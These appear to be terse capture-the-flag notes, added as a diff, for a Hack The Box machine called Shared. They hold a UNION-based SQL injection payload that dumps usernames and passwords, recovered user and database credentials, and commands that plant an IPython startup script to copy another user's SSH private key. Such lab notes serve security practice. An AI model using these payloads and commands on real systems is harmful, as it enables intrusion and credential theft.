@@ -1,0 +1,16 @@
+--> checkout.shared.htb
+SQLi-Payload [custom_cart]: "MFDSVHQr' AND 1=2 UNION SELECT 1, group_concat(id,0x3a,username,0x3a,password),3 FROM user-- -"
+
+user: james_mason
+pass: Soleil101
+
+define('DBHOST','localhost');
+define('DBUSER','checkout');
+define('DBPWD','a54$K_M4?DdT^HUk');
+define('DBNAME','checkout');
+
+mkdir -m 777 /opt/scripts_review/profile_default/
+mkdir -m 777 /opt/scripts_review/profile_default/startup
+echo "import os;os.system('cat ~/.ssh/id_rsa > ~/dan_smith.key')" > /opt/scripts_review/profile_default/startup/poc.py
+
+user: dan_smith
